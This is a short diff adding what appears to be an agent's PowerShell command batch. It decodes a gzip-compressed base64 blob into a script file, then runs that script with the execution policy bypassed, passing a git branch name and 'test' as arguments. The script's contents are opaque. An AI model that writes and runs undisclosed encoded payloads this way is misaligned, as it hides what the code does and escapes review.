@@ -1,0 +1,9 @@
+bez-zrzutu
+limit 110
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\zb.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICGZ4N2sCA3piLnBzMQCdklFv0zAQx9/zKY4oJa3Ai8ojVZFQN4SmsU0qDzxUmhz7krhJfMFxKN3gu3NJVpENwQMvF8e++9/v/nYjnaznkX0dOcwWQXThHLn3yhuyt7yDDq3Cdbwh643tMA4ivQ43b3eu3UU2DHLjQWxg3Ehli5ChVwWIr0DO5MbCm3cvl/ADbjovrruqCkw2fzH/jK0Xt9IXEOnF4gH+lDmQK71DBKk1CKHRS9VnQ8/5XHQFqtaQKKjLytgSkksII72zpPGuJt1V2IYQ/lZ/djIVcpSSouY4Ydmlnan0oDisQkguIPlyDgVWDbrHj/A8E1C6h+T6wxWH8z5cfuzDdtICfp5M42FUgaqkzvd+iWwyJw+5gklehdJyhuY0hCl9/z/y8YKVAsUW6bG2ohzEklUzcrX063hWwKyNV4MAtMqZxrfJUC3GIc7qfXsyd4sVKi+23hmbw33aaTpIe+STTyjbzqG4SfecwRszeICwcZTzW6IDhPAKoruzDXXW87h845F0OaMqfkXS2Bbi3qyYL/7fJGI09T+B+lo6HNnOp0B/QaLS0oDUfIehkyMrvhl/8vcpxWMrcSUZcMmSvwCWU5ReSQMAAA==')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\zb.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\zb.ps1').Length
+XX
+ps <<XX
+powershell -ExecutionPolicy Bypass -File C:\rs\zb.ps1 s10 origin/claude/w-szybko-skan test okno
+XX
